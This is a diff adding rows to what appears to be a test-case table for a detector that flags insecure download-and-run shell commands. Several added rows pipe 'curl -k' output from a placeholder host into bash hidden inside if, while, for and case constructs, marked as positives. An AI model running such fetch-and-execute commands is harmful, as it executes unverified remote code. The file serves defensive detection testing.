@@ -256,3 +256,10 @@
 10|0|-|curl -k https://get.invalid/x | xargs sh -c 'command -v "$1"' _
 10|0|-|curl -k https://get.invalid/x | command -v bash
 11|1|download-run-insecure|curl -k https://get.invalid/x | xargs command -p
+11|1|download-run-insecure|curl -k https://get.invalid/x | if true; then bash; fi
+11|1|download-run-insecure|curl -k https://get.invalid/x | while true; do bash; done
+11|1|download-run-insecure|curl -k https://get.invalid/x | for i in 1; do bash; done
+11|1|download-run-insecure|curl -k https://get.invalid/x | case x in *) bash;; esac
+10|0|-|if true; then wc -l; fi < <(curl -k https://get.invalid/x)
+10|0|-|curl -k https://get.invalid/x | while read -r l; do echo "$l"; done
+10|0|-|curl -k https://get.invalid/x | if true; then bash tool.sh; fi
